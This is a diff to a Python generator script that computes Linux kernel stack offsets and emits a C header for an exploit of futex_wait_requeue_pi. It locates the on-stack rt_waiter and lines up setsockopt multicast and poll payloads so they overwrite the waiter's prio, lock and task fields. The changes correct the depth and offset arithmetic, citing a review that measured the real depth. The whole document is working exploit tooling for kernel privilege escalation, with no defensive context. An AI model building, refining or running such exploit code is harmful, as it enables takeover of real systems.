@@ -108,7 +108,10 @@ def main():
 
     # SP inside fwrp is E - (frames above it); the waiter sits waiter_in_frame
     # ABOVE that SP, i.e. at E - (above) + waiter_in_frame.
-    waiter_depth = (f_sysf + f_dof) - waiter_in_frame
+    # The waiter lives in futex_wait_requeue_pi's frame, so its depth also
+    # includes f_fwrp (the review caught this: omitting it gave E-0x110 instead
+    # of the measured E-0x2d0).
+    waiter_depth = (f_sysf + f_dof + f_fwrp) - waiter_in_frame
 
     # setsockopt chain -> MCAST copy
     sy_sock = resolve("SyS_setsockopt")
@@ -193,16 +196,16 @@ def main():
 #define GL_CARRIERS_H
 
 #define CAR_WAITER_DEPTH       {waiter_depth:#x}   /* rt_waiter below Sys_futex entry */
-#define CAR_WAITER_PRIO_DEPTH  {waiter_depth+0x50:#x}
+#define CAR_WAITER_PRIO_DEPTH  {waiter_depth-0x50:#x}
 
 #define CAR_MCAST_CHAIN        {chain:#x}
 #define CAR_MCAST_DEST         {mcast_dest:#x}
 #define CAR_MCAST_PAYLOAD_LO   {mcast_lo:#x}   /* shallowest byte reached */
 #define CAR_MCAST_PAYLOAD_HI   {mcast_hi:#x}   /* deepest byte reached */
 #define CAR_MCAST_LEN          0x108
-#define CAR_MCAST_PRIO_OFF     {mcast_lo-(waiter_depth+0x50):#x}   /* payload[..] = prio */
-#define CAR_MCAST_LOCK_OFF     {mcast_lo-(waiter_depth+0x38):#x}
-#define CAR_MCAST_TASK_OFF     {mcast_lo-(waiter_depth+0x30):#x}
+#define CAR_MCAST_PRIO_OFF     {mcast_lo-waiter_depth+0x50:#x}   /* payload[..] = prio */
+#define CAR_MCAST_LOCK_OFF     {mcast_lo-waiter_depth+0x38:#x}
+#define CAR_MCAST_TASK_OFF     {mcast_lo-waiter_depth+0x30:#x}
 
 #define CAR_POLL_PAYLOAD_LO    {poll_lo:#x}
 #define CAR_POLL_LEN           0xf0
